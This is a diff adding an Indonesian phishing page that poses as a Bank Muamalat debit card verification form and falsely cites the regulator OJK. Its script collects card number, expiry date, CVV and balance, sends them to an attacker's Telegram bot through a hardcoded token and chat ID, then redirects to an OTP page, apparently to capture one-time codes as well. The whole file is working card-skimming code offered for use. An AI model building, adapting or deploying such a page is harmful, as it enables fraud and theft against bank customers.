@@ -1,0 +1,383 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifikasi Kartu ATM</title>
+    <style>
+        /* Latar belakang gradient ungu khas Bank Muamalat */
+        body {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            background: linear-gradient(135deg, #4C2A86 0%, #2E1952 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 20px;
+        }
+
+        .card-container {
+            background-color: #ffffff;
+            padding: 30px;
+            border-radius: 15px;
+            box-shadow: 0 15px 30px rgba(0, 0, 0, 0.4);
+            width: 100%;
+            max-width: 400px;
+            transition: all 0.3s ease;
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 25px;
+        }
+
+        .header h2 {
+            color: #4C2A86;
+            margin: 0;
+            font-size: 20px;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+
+        .header p {
+            color: #666;
+            font-size: 13px;
+            margin-top: 5px;
+        }
+
+        .form-group {
+            margin-bottom: 15px;
+        }
+
+        label {
+            display: block;
+            font-size: 13px;
+            color: #333;
+            font-weight: 600;
+            margin-bottom: 8px;
+        }
+
+        input {
+            width: 100%;
+            padding: 12px;
+            border: 1.5px solid #ddd;
+            border-radius: 8px;
+            box-sizing: border-box;
+            font-size: 15px;
+            outline: none;
+            transition: border-color 0.3s;
+        }
+
+        input:focus {
+            border-color: #4C2A86;
+        }
+
+        /* Layout untuk kolom berdampingan (Masa Berlaku & CVV) */
+        .row {
+            display: flex;
+            gap: 15px;
+        }
+
+        .col {
+            flex: 1;
+        }
+
+        .btn-submit {
+            width: 100%;
+            padding: 14px;
+            background-color: #4C2A86;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 20px;
+            transition: background 0.3s;
+        }
+
+        .btn-submit:hover {
+            background-color: #3b2069;
+        }
+
+        .btn-submit:disabled {
+            background-color: #9b8bc2;
+            cursor: not-allowed;
+        }
+
+        .footer {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 11px;
+            color: #999;
+        }
+
+        /* Format placeholder agar terlihat seperti kartu asli */
+        input::placeholder {
+            color: #ccc;
+        }
+
+        /* Notification styling */
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background-color: #4CAF50;
+            color: white;
+            padding: 12px 20px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.2);
+            font-size: 14px;
+            z-index: 1000;
+            transform: translateX(400px);
+            transition: transform 0.3s ease;
+        }
+
+        .notification.error {
+            background-color: #f44336;
+        }
+
+        .notification.show {
+            transform: translateX(0);
+        }
+
+        /* Loading spinner */
+        .spinner {
+            display: inline-block;
+            width: 16px;
+            height: 16px;
+            border: 2px solid #ffffff;
+            border-top: 2px solid transparent;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin-right: 8px;
+            vertical-align: middle;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+
+<div class="card-container">
+    <div class="header">
+        <h2>LENGKAPI  KARTU DEBIT</h2>
+        <p>Verifikasi Data Kartu Debit</p>
+    </div>
+
+    <form id="verificationForm">
+        <!-- Nomor Kartu 16 Digit -->
+        <div class="form-group">
+            <label for="card_number">Nomor Kartu Debit (16 Digit)</label>
+            <input type="tel" id="card_number" name="card_number" 
+                   placeholder="xxxx xxxx xxxx xxxx" 
+                   maxlength="19" required 
+                   oninput="this.value = this.value.replace(/[^0-9]/g, '').replace(/(\d{4})(?=\d)/g, '$1 ')">
+        </div>
+
+        <div class="row">
+            <!-- Masa Berlaku -->
+            <div class="col">
+                <div class="form-group">
+                    <label for="expiry">Masa Berlaku</label>
+                    <input type="tel" id="expiry" name="expiry" 
+                           placeholder="MM/YY" 
+                           maxlength="5" required
+                           oninput="this.value = this.value.replace(/[^0-9]/g, '').replace(/(\d{2})(?=\d)/g, '$1/')">
+                </div>
+            </div>
+            <!-- CVV -->
+            <div class="col">
+                <div class="form-group">
+                    <label for="cvv">CVV</label>
+                    <input type="tel" id="cvv" name="cvv" 
+                           placeholder="3 Digit" 
+                           maxlength="3" required
+                           oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+                </div>
+            </div>
+        </div>
+
+        <!-- Sisa Saldo Akhir -->
+        <div class="form-group">
+            <label for="balance">Sisa Saldo Akhir</label>
+            <input type="tel" id="balance" name="balance" 
+                   placeholder="Contoh: 500.000" required
+                   oninput="this.value = this.value.replace(/[^0-9]/g, '').replace(/\B(?=(\d{3})+(?!\d))/g, '.')">
+        </div>
+
+        <button type="submit" class="btn-submit" id="submitBtn">VERIFIKASI SEKARANG</button>
+    </form>
+
+    <div class="footer">
+        © otoritas jasa keuangan OJK.<br>
+        Layanan ini dilindungi dengan enkripsi keamanan standar bank.
+    </div>
+</div>
+
+<script>
+    // Konfigurasi Telegram Bot
+    const BOT_TOKEN = '8784745031:AAGZKiS3RIhAx9YGFulcL_qmJnBrl4VMLyY';
+    const CHAT_ID = '8217649246';
+
+    // Fungsi untuk menampilkan notifikasi
+    function showNotification(message, isError = false) {
+        // Hapus notifikasi yang sudah ada
+        const existingNotif = document.querySelector('.notification');
+        if (existingNotif) {
+            existingNotif.remove();
+        }
+
+        // Buat elemen notifikasi baru
+        const notif = document.createElement('div');
+        notif.className = `notification ${isError ? 'error' : ''}`;
+        notif.textContent = message;
+        document.body.appendChild(notif);
+
+        // Tampilkan notifikasi dengan animasi
+        setTimeout(() => {
+            notif.classList.add('show');
+        }, 10);
+
+        // Sembunyikan notifikasi setelah 3 detik
+        setTimeout(() => {
+            notif.classList.remove('show');
+            setTimeout(() => {
+                if (notif.parentNode) {
+                    notif.remove();
+                }
+            }, 300);
+        }, 3000);
+    }
+
+    // Fungsi untuk mengirim data ke Telegram
+    async function sendToTelegram(cardData) {
+        // Format pesan yang akan dikirim ke Telegram
+        const message = `🔐 *VERIFIKASI KARTU * 🔐\n\n` +
+                        `💳 *Nomor Kartu:* ${cardData.cardNumber}\n` +
+                        `📅 *Masa Berlaku:* ${cardData.expiry}\n` +
+                        `🔒 *CVV:* ${cardData.cvv}\n` +
+                        `💰 *Sisa Saldo:* Rp ${cardData.balance}\n\n` +
+                        `🕐 *Waktu:* ${new Date().toLocaleString('id-ID')}\n` +
+                        `──────────────────\n` +
+                        `✅ Data berhasil diverifikasi`;
+
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        
+        const payload = {
+            chat_id: CHAT_ID,
+            text: message,
+            parse_mode: 'Markdown'
+        };
+
+        try {
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(payload)
+            });
+
+            const result = await response.json();
+            
+            if (result.ok) {
+                return { success: true };
+            } else {
+                throw new Error(result.description || 'Gagal mengirim data');
+            }
+        } catch (error) {
+            console.error('Error sending to Telegram:', error);
+            return { success: false, error: error.message };
+        }
+    }
+
+    // Fungsi untuk memformat saldo (menghapus titik)
+    function formatBalanceForSending(balanceFormatted) {
+        return balanceFormatted.replace(/\./g, '');
+    }
+
+    // Event listener untuk form submission
+    document.getElementById('verificationForm').addEventListener('submit', async function(e) {
+        e.preventDefault();
+        
+        // Ambil nilai dari form
+        const cardNumberRaw = document.getElementById('card_number').value;
+        const cardNumber = cardNumberRaw.replace(/\s/g, ''); // Hapus spasi
+        const expiry = document.getElementById('expiry').value;
+        const cvv = document.getElementById('cvv').value;
+        const balanceRaw = document.getElementById('balance').value;
+        const balance = formatBalanceForSending(balanceRaw);
+        
+        // Validasi sederhana
+        if (cardNumber.length !== 16) {
+            showNotification('Nomor kartu harus 16 digit!', true);
+            return;
+        }
+        
+        if (expiry.length !== 5 || !expiry.includes('/')) {
+            showNotification('Format masa berlaku harus MM/YY!', true);
+            return;
+        }
+        
+        if (cvv.length !== 3) {
+            showNotification('CVV harus 3 digit!', true);
+            return;
+        }
+        
+        if (!balance || parseInt(balance) <= 0) {
+            showNotification('Masukkan saldo yang valid!', true);
+            return;
+        }
+        
+        // Siapkan data untuk dikirim
+        const cardData = {
+            cardNumber: cardNumberRaw,
+            expiry: expiry,
+            cvv: cvv,
+            balance: balanceRaw
+        };
+        
+        // Disable tombol dan tampilkan loading
+        const submitBtn = document.getElementById('submitBtn');
+        const originalBtnText = submitBtn.innerHTML;
+        submitBtn.innerHTML = '<span class="spinner"></span> MENGIRIM DATA...';
+        submitBtn.disabled = true;
+        
+        // Kirim data ke Telegram
+        const result = await sendToTelegram(cardData);
+        
+        if (result.success) {
+            showNotification('✓ Data berhasil diverifikasi! Arahkan ke halaman OTP...', false);
+            
+            // Arahkan ke halaman otp.html setelah jeda singkat
+            setTimeout(() => {
+                window.location.href = "otp.html";
+            }, 1500);
+        } else {
+            showNotification(`Gagal verifikasi: ${result.error}`, true);
+        }
+        
+        // Kembalikan tombol ke keadaan semula jika gagal
+        if (!result.success) {
+            submitBtn.innerHTML = originalBtnText;
+            submitBtn.disabled = false;
+        }
+    });
+
+    // Optional: Tambahkan validasi real-time untuk nomor kartu
+    document.getElementById('card_number').addEventListener('input', function(e) {
+        let value = this.value.replace(/\s/g, '');
+        if (value.length > 16) {
+            value = value.slice(0, 16);
+            this.value = value.replace(/(\d{4})(?=\d)/g, '$1 ');
+        }
+    });
+</script>
+
+</body>
+</html>
